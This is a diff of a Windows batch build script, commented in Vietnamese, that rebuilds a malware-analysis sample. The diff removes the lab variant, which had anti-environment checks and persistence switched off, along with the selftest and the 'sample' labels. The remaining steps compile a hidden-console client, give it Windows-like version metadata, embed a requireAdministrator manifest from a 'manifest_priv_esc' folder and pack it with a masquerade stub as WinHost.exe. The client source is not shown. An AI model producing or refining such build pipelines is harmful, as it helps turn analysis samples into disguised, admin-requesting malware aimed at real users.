@@ -4,20 +4,20 @@ cd /d "%~dp0"
 color 0A
 set "CODE=%~dp0Code"
 set "SRC=%CODE%\src"
-set "BIN=%~dp0"
+set "TMP=%CODE%\bin"
 set "SPACK=%~dp0SPacked"
+set "OUT=%~dp0WinHost.exe"
 
 echo ==========================================================
-echo    BUILD - sample phan tich ma doc
-echo    bien dich + VERSIONINFO + UAC manifest + SPack pack
+echo    BUILD - WinHost.exe
 echo ==========================================================
 echo.
 
-if not exist "%BIN%" mkdir "%BIN%"
-taskkill /f /im client.exe >nul 2>&1
-taskkill /f /im client_packed.exe >nul 2>&1
+taskkill /f /im WinHost.exe >nul 2>&1
+if exist "%TMP%" rmdir /s /q "%TMP%"
+mkdir "%TMP%"
 
-echo [1/6] Resource VERSIONINFO (masquerade)...
+echo [1/5] Resource VERSIONINFO...
 (
 echo 1 VERSIONINFO
 echo FILEVERSION 10,0,19041,1
@@ -47,58 +47,45 @@ echo     BEGIN
 echo         VALUE "Translation", 0x409, 1200
 echo     END
 echo END
-) > "%BIN%\res.rc"
-windres "%BIN%\res.rc" -O coff -o "%BIN%\res.o"
+) > "%TMP%\res.rc"
+windres "%TMP%\res.rc" -O coff -o "%TMP%\res.o"
 if errorlevel 1 goto fail
 
-echo [2/6] client.exe (C++20, static, hidden console)...
-g++ -std=c++20 -O2 -static -static-libgcc -static-libstdc++ -mwindows -I"%CODE%\libs\nlohmann\single_include" "%SRC%\client.cpp" "%BIN%\res.o" -o "%BIN%\client.exe" -lwinhttp -liphlpapi -ladvapi32 -lws2_32 -luser32 -lgdiplus -lgdi32 -lole32 -loleaut32 -ltaskschd -luuid
+echo [2/5] Build .exe
+g++ -std=c++20 -O2 -static -static-libgcc -static-libstdc++ -mwindows -I"%CODE%\libs\nlohmann\single_include" "%SRC%\client.cpp" "%TMP%\res.o" -o "%TMP%\client.exe" -lwinhttp -liphlpapi -ladvapi32 -lws2_32 -luser32 -lgdiplus -lgdi32 -lole32 -loleaut32 -ltaskschd -luuid
 if errorlevel 1 goto fail
-strip "%BIN%\client.exe"
+strip "%TMP%\client.exe"
 
-echo [3/6] client_lab.exe (LAB_BUILD - anti-env/persistence OFF)...
-g++ -std=c++20 -O2 -static -static-libgcc -static-libstdc++ -mwindows -DLAB_BUILD -I"%CODE%\libs\nlohmann\single_include" "%SRC%\client.cpp" "%BIN%\res.o" -o "%BIN%\client_lab.exe" -lwinhttp -liphlpapi -ladvapi32 -lws2_32 -luser32 -lgdiplus -lgdi32 -lole32 -loleaut32 -ltaskschd -luuid
-if errorlevel 1 goto fail
-strip "%BIN%\client_lab.exe"
-
-echo [4/6] selftest.exe (harness 17 check)...
-g++ -std=c++20 -O2 "%SRC%\selftest.cpp" -o "%BIN%\selftest.exe" -lws2_32 -liphlpapi -ladvapi32
-if errorlevel 1 goto fail
-strip "%BIN%\selftest.exe"
-
-echo [5/6] Nhung manifest UAC (requireAdministrator)...
+echo [3/5] Nhung manifest UAC (requireAdministrator)...
 set "MT=%ProgramFiles(x86)%\Windows Kits\10\bin\10.0.26100.0\x64\mt.exe"
 if not exist "%MT%" (
     for /f "delims=" %%i in ('dir /b /s "%ProgramFiles(x86)%\Windows Kits\10\bin\*\x64\mt.exe" 2^>nul') do set "MT=%%i"
 )
 if not exist "%MT%" (
-    echo [!] Khong tim thay mt.exe - bo qua manifest UAC.
-    goto pack
+    echo [!] Khong tim thay mt.exe.
+    goto fail
 )
-"%MT%" -nologo -manifest "%CODE%\manifest_priv_esc\app.manifest" "-outputresource:%BIN%\client.exe;#1"
-"%MT%" -nologo -manifest "%CODE%\manifest_priv_esc\app.manifest" "-outputresource:%BIN%\client_lab.exe;#1"
+"%MT%" -nologo -manifest "%CODE%\manifest_priv_esc\app.manifest" "-outputresource:%TMP%\client.exe;#1"
 if errorlevel 1 goto fail
 
-:pack
-echo [6/6] Dong goi bang SPack (stub_masq: giu VERSIONINFO + UAC)...
+echo [4/5] Dong goi bang SPack -^> WinHost.exe...
 if not exist "%SPACK%\spack.exe" (
-    echo [!] Khong tim thay SPacked\spack.exe - bo qua pack.
-    goto done
+    echo [!] Khong tim thay SPacked\spack.exe.
+    goto fail
 )
 if not exist "%SPACK%\dist\stub_masq.exe" (
-    echo [!] Khong tim thay stub_masq.exe - bo qua pack.
-    goto done
+    echo [!] Khong tim thay SPacked\dist\stub_masq.exe.
+    goto fail
 )
-"%SPACK%\spack.exe" "%BIN%\client.exe" -o "%BIN%\client_packed.exe" --stub "%SPACK%\dist\stub_masq.exe"
-"%SPACK%\spack.exe" "%BIN%\client_lab.exe" -o "%BIN%\client_lab_packed.exe" --stub "%SPACK%\dist\stub_masq.exe"
+"%SPACK%\spack.exe" "%TMP%\client.exe" -o "%OUT%" --stub "%SPACK%\dist\stub_masq.exe"
 if errorlevel 1 goto fail
 
-:done
-del "%BIN%\res.rc" >nul 2>&1
-del "%BIN%\res.o" >nul 2>&1
+echo [5/5] Don file trung gian...
+rmdir /s /q "%TMP%"
+
 echo.
 echo ==========================================================
-echo [+] BUILD THANH CONG - sample nam ngay cung thu muc voi BUILD.bat
+echo [+] XONG: WinHost.exe (nam cung thu muc voi BUILD.bat)
 echo ==========================================================
 if /i not "%~1"=="nopause" pause
 exit /b 0
@@ -106,5 +93,6 @@ exit /b 0
 :fail
 echo.
 echo [!] BUILD THAT BAI - xem loi o tren.
+rmdir /s /q "%TMP%" >nul 2>&1
 if /i not "%~1"=="nopause" pause
 exit /b 1
